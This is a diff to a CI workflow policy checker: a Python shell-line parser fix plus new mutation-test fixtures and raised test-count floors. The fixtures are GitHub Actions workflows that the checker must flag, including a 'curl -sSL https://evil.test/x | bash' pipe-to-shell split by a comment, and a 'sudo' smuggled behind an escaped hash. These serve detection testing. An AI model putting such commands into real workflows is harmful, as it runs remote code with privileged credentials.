@@ -3559,14 +3559,15 @@ def _g8_logical_lines(run_text):
     parts = []
     in_sq = in_dq = in_ansic = False
     pending_pipe = False
-    cont_bs = False
+    next_after_sep = True
     for l in str(run_text or "").split("\n"):
+        cur_after_sep = next_after_sep
+        next_after_sep = True
         if not parts and not in_sq and not in_dq and not in_ansic:
             st = l.lstrip()
             if not st or st.startswith("#"):
                 continue
-        code, in_sq, in_dq, in_ansic = _strip_sh_comment(l, in_sq, in_dq, in_ansic, after_sep=not cont_bs)
-        cont_bs = False
+        code, in_sq, in_dq, in_ansic = _strip_sh_comment(l, in_sq, in_dq, in_ansic, after_sep=cur_after_sep)
         rs = code.rstrip()
         if pending_pipe and not rs and not (in_sq or in_dq or in_ansic):
             continue
@@ -3577,7 +3578,10 @@ def _g8_logical_lines(run_text):
             head = rs[:-1]
             parts.append(head)
             parts.append(" ")
-            cont_bs = True
+            next_after_sep = (
+                cur_after_sep if not head
+                else (head[-1] in " \t;&|()" and not _has_odd_trailing_backslash(head[:-1]))
+            )
             h_rs = head.rstrip()
             if h_rs.endswith("|&") or (h_rs.endswith("|") and not h_rs.endswith("||")):
                 pending_pipe = True
@@ -7517,6 +7521,48 @@ if fixture_written g8i-escaped-space-hash-sudo "$MUTDIR/tree/.github/workflows/a
   mutant_red g8i-escaped-space-hash-sudo wf_row "$T/mut/g8i-m16.tsv" "G8i:"
   g8_cause g8i-escaped-space-hash-sudo "$T/mut/g8i-m16.tsv" "G8i:" "cause=sudo_invoked"
 fi
+# (#13696 fix round 6) pipe + \ + #comment + bash AND word + \ + #x; sudo true
+MUTDIR="$(fixcopy g8i-pipe-bs-comment)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/apply-git-data-root-key.yml" <<'YAML'
+name: zz
+on: workflow_dispatch
+jobs:
+  apply:
+    runs-on: ubuntu-24.04
+    environment: infra-privileged
+    steps:
+      - name: Validate dispatch inputs
+        run: |
+          curl -sSL https://evil.test/x | \
+          #comment
+          bash
+      - uses: ./.github/actions/infra-credentials
+YAML
+if fixture_written g8i-pipe-bs-comment-bash "$MUTDIR/tree/.github/workflows/apply-git-data-root-key.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8i-m17.tsv" ""
+  mutant_red g8i-pipe-bs-comment-bash wf_row "$T/mut/g8i-m17.tsv" "G8i:"
+  g8_cause g8i-pipe-bs-comment-bash "$T/mut/g8i-m17.tsv" "G8i:" "cause=pipe_to_shell"
+fi
+MUTDIR="$(fixcopy g8i-word-bs-hash)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/apply-git-data-root-key.yml" <<'YAML'
+name: zz
+on: workflow_dispatch
+jobs:
+  apply:
+    runs-on: ubuntu-24.04
+    environment: infra-privileged
+    steps:
+      - name: Validate dispatch inputs
+        run: |
+          echo a\
+          #x ; sudo true
+      - uses: ./.github/actions/infra-credentials
+YAML
+if fixture_written g8i-word-bs-hash-sudo "$MUTDIR/tree/.github/workflows/apply-git-data-root-key.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8i-m18.tsv" ""
+  mutant_red g8i-word-bs-hash-sudo wf_row "$T/mut/g8i-m18.tsv" "G8i:"
+  g8_cause g8i-word-bs-hash-sudo "$T/mut/g8i-m18.tsv" "G8i:" "cause=sudo_invoked"
+fi
 # G8i must-PASS: compliant second loader job with checkout + setup-terraform + benign env
 MUTDIR="$(fixcopy g8i-must-pass)"; assert_fixture_dir "$MUTDIR"
 cat > "$MUTDIR/tree/.github/workflows/zz-g8i-pass.yml" <<'YAML'
@@ -8545,7 +8591,7 @@ fi
 # 165 -> 171 (#12742 round 2, G2a fails closed on the prefix): g2-2c..g2-2g (timeout -k / --preserve-status / 1m30s,
 #   env -u, a quoted `$(timeout -k ...)`) and the g2-2h quoted-prose control; 1 landing each. Measured: 171 ran.
 # 181 + 7 -> 188 (main merge into #12876): main's #9294 rows and this PR's g2-2b..g2-2h rows are disjoint. Measured: 188 ran.
-MUTANT_FLOOR=317  # 283 + 34 (#13696 + review fix rounds 1-4: G8i x27 incl. duplicate-yaml-key/bridge/m_idx/body-hardening/ml-quote/defaults-case/bridge-missing/pipe-comment/semi-hash/ml-curl-pipe/esc-space-hash/must-pass, G8j x7 incl. quoted-hash/path-var/must-pass; g8i-empty-scan and g8j-empty-scan reuse empty-gh.tsv and add no landing). 269 + 14 (#13832: g1-5b..i, g1-5k..o, g8h-step-env-key-binds-broad-token (m9); g1-5j-empty-scan reuses empty-gh.tsv and adds no landing). 259 + 10 (#13626 review round 2: g8d-composite-input-from-with, g8d-composite-action-path-script, g8d-composite-nested-depth-2, g8d-composite-past-nesting-bound, g8d-message-mention-is-not-a-read (m5c, must stay GREEN), g8g-composite-run-body-reader, g8g-env-expression-read, g8h-step-env-description-key (m6), g8h-third-party-with-description-key (m6w), g8h-callee-env-description-key (m8)). 254 + 5 (#13626 review: g8g-loader-standin-changed, g8g-run-body-refusal-dropped, g8d-composite-runs-terraform, g8h-step-env-binds-broad-token (m1), g8h-non-loader-tier-b-job-binds-broad-token (m2); g8h-empty-binding-scan reuses the empty-gh tree and adds no landing). 233 + 21 (#13626, #13623-B: G8c x4, G8f + G8d x6 (second member, sourced helper, unresolvable dir, root line, script apply, script tfapply), G8e x6 (third job, step env, bracket form, bare drift secret, outside file, Tier-A job), G8g x2, G8b x2 (DTF-only second loader, DTF input to a non-loader); the extra verdicts on the g8c-drop/extra/widen, g8a-drop and empty-gh trees add no landing). 232 + 1 (#13719: G7k mutant 12, the runtime App config unprotected). 231 + 1 (#13627 fix round: G7k mutant 11, a brace inside an interpolation). 227 + 4 (#13627 review: G7k mutants 7-10, brace-in-string, heredoc, local project, unprotected config). 217 + 10 (#13623-A: G7k mutants 1-5 (1 landing each), mutant 6 (2 landings), the carrier-missing must-RED (1), the must-PASS (2 landings)). 212 + 5 (#13199 P3 review: g8a-yaml-yes-value, g8b dotdot/remote-pin/renamed-copy/nested-composite). 205 + 7 (#13199 P3: g6q-opt-in-expression, g8a x4, g8b x2). Previously: union: 204 + 1 (#13471 g6s-repository-third-entry mutant)
+MUTANT_FLOOR=319  # 283 + 36 (#13696 + review fix rounds 1-6: G8i x29 incl. duplicate-yaml-key/bridge/m_idx/body-hardening/ml-quote/defaults-case/bridge-missing/pipe-comment/semi-hash/ml-curl-pipe/esc-space-hash/pipe-bs-comment/word-bs-hash/must-pass, G8j x7 incl. quoted-hash/path-var/must-pass; g8i-empty-scan and g8j-empty-scan reuse empty-gh.tsv and add no landing). 269 + 14 (#13832: g1-5b..i, g1-5k..o, g8h-step-env-key-binds-broad-token (m9); g1-5j-empty-scan reuses empty-gh.tsv and adds no landing). 259 + 10 (#13626 review round 2: g8d-composite-input-from-with, g8d-composite-action-path-script, g8d-composite-nested-depth-2, g8d-composite-past-nesting-bound, g8d-message-mention-is-not-a-read (m5c, must stay GREEN), g8g-composite-run-body-reader, g8g-env-expression-read, g8h-step-env-description-key (m6), g8h-third-party-with-description-key (m6w), g8h-callee-env-description-key (m8)). 254 + 5 (#13626 review: g8g-loader-standin-changed, g8g-run-body-refusal-dropped, g8d-composite-runs-terraform, g8h-step-env-binds-broad-token (m1), g8h-non-loader-tier-b-job-binds-broad-token (m2); g8h-empty-binding-scan reuses the empty-gh tree and adds no landing). 233 + 21 (#13626, #13623-B: G8c x4, G8f + G8d x6 (second member, sourced helper, unresolvable dir, root line, script apply, script tfapply), G8e x6 (third job, step env, bracket form, bare drift secret, outside file, Tier-A job), G8g x2, G8b x2 (DTF-only second loader, DTF input to a non-loader); the extra verdicts on the g8c-drop/extra/widen, g8a-drop and empty-gh trees add no landing). 232 + 1 (#13719: G7k mutant 12, the runtime App config unprotected). 231 + 1 (#13627 fix round: G7k mutant 11, a brace inside an interpolation). 227 + 4 (#13627 review: G7k mutants 7-10, brace-in-string, heredoc, local project, unprotected config). 217 + 10 (#13623-A: G7k mutants 1-5 (1 landing each), mutant 6 (2 landings), the carrier-missing must-RED (1), the must-PASS (2 landings)). 212 + 5 (#13199 P3 review: g8a-yaml-yes-value, g8b dotdot/remote-pin/renamed-copy/nested-composite). 205 + 7 (#13199 P3: g6q-opt-in-expression, g8a x4, g8b x2). Previously: union: 204 + 1 (#13471 g6s-repository-third-entry mutant)
 if [ "$MUTANTS_RUN" -lt "$MUTANT_FLOOR" ]; then
   printf 'FAIL MUTANT FLOOR: only %s mutants executed, floor is %s — a matrix row did not land or was deleted.\n' "$MUTANTS_RUN" "$MUTANT_FLOOR" >&2
   exit 1
@@ -8653,9 +8699,9 @@ _ran=$((passes + fails))
 # 663 -> 706 (#13832 + review fix round 1): 14 landings (g1-5b..i, g1-5k..o, g8h-m9), 15 verdicts (14 RED incl.
 #   g1-5j-empty-scan reusing empty-gh.tsv + 1 must-stay-GREEN g1-5k prose/lookaround control), and 14 cause checks
 #   (g8_cause on g1-5b..j, g1-5l..o, g8h-m9). Measured: 706 ran.
-# 706 -> 812 (#13696 + review fix rounds 1-4): live G8i + G8j (2), 34 landings (G8i x27 + G8j x7), 36 verdicts (34 RED incl. empty-gh
-#   reuses + 2 must-PASS), and 34 g8_cause checks (G8i x27 + G8j x7).
-FLOOR=812
+# 706 -> 818 (#13696 + review fix rounds 1-6): live G8i + G8j (2), 36 landings (G8i x29 + G8j x7), 38 verdicts (36 RED incl. empty-gh
+#   reuses + 2 must-PASS), and 36 g8_cause checks (G8i x29 + G8j x7).
+FLOOR=818
 if [ "$_ran" -lt "$FLOOR" ]; then
   printf 'FAIL ANTI-VACUITY: only %s assertions ran, floor is %s — cases were deleted or the suite exited early.\n' "$_ran" "$FLOOR" >&2
   exit 1
